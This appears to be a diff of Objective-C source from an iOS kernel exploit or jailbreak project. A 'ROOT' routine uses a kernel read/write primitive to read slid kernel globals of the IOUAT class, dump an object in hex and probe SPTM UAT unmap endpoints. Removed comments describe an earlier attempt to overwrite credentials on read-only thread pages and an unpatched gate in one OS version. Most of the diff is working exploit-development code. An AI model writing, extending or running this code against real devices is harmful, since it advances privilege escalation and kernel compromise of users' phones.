@@ -65,27 +65,35 @@ void DemoRun(BOOL remoteCall, void (^completion)(BOOL)) {
     });
 }
 
-#pragma mark - ROOT (UAT unmap endpoint reachability probe)
+#pragma mark - ROOT (IOUAT object probe via KRW)
 
-// History: the ANE max-store attempt against thread_ro (an SPTM read-only
-// page) panicked at 20:51 on 2027-01-01 with a kernel data abort in
-// AppleH11ANEInterface writing the threads_ro page (far 0xffffffe059fb94b8,
-// x8/x9 = scratch fake cred). ANE DMA cannot reach SPTM read-only pages, so
-// that route is closed.
-//
-// Current route (UAT_GATE_2701.md): on 27.0.1 the four SPTM UAT endpoints
-// (REMOVE_CTX_ID / UNMAP_CONTINUE / PREPARE_FW_UNMAP_CONTINUE / UNMAP_TABLE)
-// lack the Dekker gate that 27.2 adds. This probe only checks whether the
-// unmap endpoints are reachable from an ordinary app: it reads the
-// kern.sptm.event_counters.UAT_UNMAP_* sysctls, allocates and frees Metal
-// buffers (GPU pages go through IOUAT map/unmap), and reports the deltas.
-// It performs no kernel writes.
+// The four SPTM UAT endpoints (REMOVE_CTX_ID / UNMAP_CONTINUE /
+// PREPARE_FW_UNMAP_CONTINUE / UNMAP_TABLE) are driven by the kernel's
+// IOUnifiedAddressTranslator (IOUAT) class. iouat_bootstrap (kernel text
+// 0xfffffff00a9830f4) keeps its state in kernel globals at
+// 0xfffffff00ad6a510 (mode), +0x518 (state), +0x520 (debug), +0x528,
+// +0x530 (instance pointer). This probe reads those globals with KRW, dumps
+// the instance, then allocates/frees Metal buffers and re-reads to look for
+// unmap activity. It only reads kernel memory; no kernel writes.
 
-static uint64_t RootReadCounter(const char* name) {
+static uint64_t RootReadK64(uint64_t address) {
     uint64_t value = 0;
-    size_t size = sizeof(value);
-    if (sysctlbyname(name, &value, &size, NULL, 0) != 0) return ~0ULL;
+    if (krw_kreadbuf(address, &value, sizeof(value)) != KRWStatusOK) return 0;
     return value;
+}
+
+static void RootEmitHex(void (^emit)(NSString*), NSString* tag, uint64_t address, size_t length) {
+    uint8_t bytes[0x80];
+    if (length > sizeof(bytes)) length = sizeof(bytes);
+    if (krw_kreadbuf(address, bytes, length) != KRWStatusOK) {
+        emit([NSString stringWithFormat:@"%@ unreadable %#llx", tag, address]);
+        return;
+    }
+    NSMutableString* line = [NSMutableString stringWithFormat:@"%@ %#llx:", tag, address];
+    for (size_t i = 0; i < length; ++i) {
+        [line appendFormat:@"%@%02x", (i % 8 == 0) ? @" " : @"", bytes[i]];
+    }
+    emit(line);
 }
 
 void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
@@ -95,45 +103,53 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
         if (log) log(line);
     } copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-      emit(@"start: UAT unmap endpoint probe");
-      const char* kMarked = "kern.sptm.event_counters.UAT_UNMAP_MARKED";
-      const char* kProcessed = "kern.sptm.event_counters.UAT_UNMAP_PROCESSED";
-      const char* kUnmarked = "kern.sptm.event_counters.UAT_UNMAP_UNMARKED";
-      uint64_t m0 = RootReadCounter(kMarked), p0 = RootReadCounter(kProcessed), u0 = RootReadCounter(kUnmarked);
-      emit([NSString stringWithFormat:@"before marked=%llu processed=%llu unmarked=%llu", m0, p0, u0]);
-
-      id<MTLDevice> device = MTLCreateSystemDefaultDevice();
-      emit([NSString stringWithFormat:@"metal device=%@", device ? device.name : @"(nil)"]);
-      if (!device) {
-          emit(@"Metal device unavailable");
+      emit(@"start: IOUAT object probe");
+      int status = krw_init(^(NSString* line) { emit(line); });
+      if (status != KRWStatusOK) {
+          emit([NSString stringWithFormat:@"krw_init failed (%d): %@", status, krw_last_error()]);
+          krw_deinit();
           finish(NO);
           return;
       }
-      const NSUInteger count = 64, length = 1 << 16;
-      NSMutableArray* buffers = [NSMutableArray arrayWithCapacity:count];
-      for (NSUInteger i = 0; i < count; ++i) {
-          id<MTLBuffer> buffer = [device newBufferWithLength:length options:MTLResourceStorageModeShared];
-          if (buffer) [buffers addObject:buffer];
-      }
-      emit([NSString stringWithFormat:@"allocated %lu buffers (%lu bytes each)", (unsigned long)buffers.count, (unsigned long)length]);
-      uint64_t m1 = RootReadCounter(kMarked), p1 = RootReadCounter(kProcessed), u1 = RootReadCounter(kUnmarked);
-      emit([NSString stringWithFormat:@"after alloc marked=%llu processed=%llu unmarked=%llu", m1, p1, u1]);
-
-      [buffers removeAllObjects];
-      buffers = nil;
-      usleep(800 * 1000);
-      uint64_t m2 = RootReadCounter(kMarked), p2 = RootReadCounter(kProcessed), u2 = RootReadCounter(kUnmarked);
-      emit([NSString stringWithFormat:@"after free marked=%llu processed=%llu unmarked=%llu", m2, p2, u2]);
-
-      BOOL readable = (m0 != ~0ULL) || (p0 != ~0ULL) || (u0 != ~0ULL);
-      BOOL changed = (m1 != m0) || (p1 != p0) || (u1 != u0) || (m2 != m0) || (p2 != p0) || (u2 != u0);
-      if (!readable) {
-          emit(@"UAT event counters not readable via sysctl");
-      } else if (changed) {
-          emit(@"UAT unmap endpoints reachable from this process");
+      KRWInfo info = krw_info();
+      uint64_t slide = info.kernelSlide;
+      uint64_t base = 0xfffffff00ad6a000ULL + slide;
+      uint64_t mode = RootReadK64(base + 0x510);
+      uint64_t state = RootReadK64(base + 0x518);
+      uint64_t debug = RootReadK64(base + 0x520);
+      uint64_t s528 = RootReadK64(base + 0x528);
+      uint64_t instance = RootReadK64(base + 0x530);
+      emit([NSString stringWithFormat:@"iouat globals base=%#llx mode=%#llx state=%#llx debug=%#llx s528=%#llx inst=%#llx",
+            base, mode, state, debug, s528, instance]);
+      if (instance && RCDemoKernelPointer(instance)) {
+          RootEmitHex(emit, @"inst", instance, 0x80);
       } else {
-          emit(@"UAT counters readable but unchanged by Metal alloc/free");
+          emit(@"iouat instance pointer is empty");
       }
-      finish(changed);
+
+      id<MTLDevice> device = MTLCreateSystemDefaultDevice();
+      emit([NSString stringWithFormat:@"metal device=%@", device ? device.name : @"(nil)"]);
+      if (device) {
+          const NSUInteger count = 64, length = 1 << 16;
+          NSMutableArray* buffers = [NSMutableArray arrayWithCapacity:count];
+          for (NSUInteger i = 0; i < count; ++i) {
+              id<MTLBuffer> buffer = [device newBufferWithLength:length options:MTLResourceStorageModeShared];
+              if (buffer) [buffers addObject:buffer];
+          }
+          emit([NSString stringWithFormat:@"allocated %lu buffers (%lu bytes each)", (unsigned long)buffers.count, (unsigned long)length]);
+          [buffers removeAllObjects];
+          buffers = nil;
+          usleep(800 * 1000);
+      }
+      uint64_t mode2 = RootReadK64(base + 0x510);
+      uint64_t state2 = RootReadK64(base + 0x518);
+      uint64_t s528b = RootReadK64(base + 0x528);
+      uint64_t instance2 = RootReadK64(base + 0x530);
+      emit([NSString stringWithFormat:@"after metal mode=%#llx state=%#llx s528=%#llx inst=%#llx", mode2, state2, s528b, instance2]);
+      if (instance2 && RCDemoKernelPointer(instance2)) {
+          RootEmitHex(emit, @"inst2", instance2, 0x80);
+      }
+      krw_deinit();
+      finish(YES);
     });
 }
